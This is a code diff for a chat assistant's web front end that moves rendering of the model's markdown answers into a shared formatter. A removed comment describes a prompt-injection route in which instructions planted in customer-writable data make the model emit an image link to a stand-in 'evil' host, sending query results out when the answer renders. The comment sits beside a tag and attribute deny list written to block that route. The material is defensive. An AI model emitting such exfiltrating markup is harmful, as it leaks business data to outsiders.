@@ -427,30 +427,10 @@
     log.scrollTop = log.scrollHeight;
   }
 
-  // Answers write "~$24K" for approximations, and marked's GFM del rule
-  // pairs those single tildes across a sentence into strikethrough (seen
-  // live 2026-08-20 on an AP summary). Answers never intentionally use
-  // strikethrough, so disable the del tokenizer -- returning undefined
-  // means "no match here" and the tildes fall through as literal text.
-  if (window.marked?.use) window.marked.use({ tokenizer: { del: () => undefined } });
-
-  // Assistant replies are markdown from Claude (tables, lists, etc.) --
-  // render to HTML and sanitize before inserting. User text and error
-  // messages stay as plain escaped text (no reason to markdown-parse them).
-  // Model text is sanitized WITHOUT anything that fetches on render: the model
-  // reads data outsiders can write (onboarding forms, Shopify order notes), so
-  // a planted instruction could otherwise emit ![](https://evil/?d=…) or a
-  // style url() that sends query results to another host the moment the
-  // answer shows (security audit 2026-10-08). Answers never need either.
-  // Same options as v3/js/chart-adapter.js answerHtml().
-  const ANSWER_PURIFY = { FORBID_TAGS: ['img', 'style', 'svg', 'video', 'audio', 'picture', 'source', 'iframe', 'object', 'embed', 'form'], FORBID_ATTR: ['style', 'srcset', 'background', 'poster'] };
-
+  // The Beacon composer and this route use the same safe formatter.
   function renderBubbleContent(content, role, isError) {
-    if (role === 'assistant' && !isError && window.marked && window.DOMPurify) {
-      const html = window.DOMPurify.sanitize(window.marked.parse(content ?? ''), ANSWER_PURIFY);
-      return { cls: 'ac-bubble ac-bubble--md', html };
-    }
-    return { cls: 'ac-bubble', html: esc(content) };
+    const html = role === 'assistant' && !isError ? window.SiloAnswerFormat?.markdown(content) : null;
+    return html == null ? { cls: 'ac-bubble', html: esc(content) } : { cls: 'ac-bubble ac-bubble--md', html };
   }
 
   // Answers eligible for "Save report" park their full context here (the
@@ -3262,9 +3242,7 @@
   }
 
   function renderSavedDetail(r) {
-    const answerHtml = (window.marked && window.DOMPurify)
-      ? window.DOMPurify.sanitize(window.marked.parse(r.answer ?? ''), ANSWER_PURIFY)
-      : esc(r.answer);
+    const answerHtml = window.SiloAnswerFormat?.markdown(r.answer) ?? esc(r.answer);
     const queries = r.queries_run || [];
     el('savedBody').innerHTML = `
       <button type="button" class="ac-report-back" data-id="${esc(r.id)}">← All reports</button>
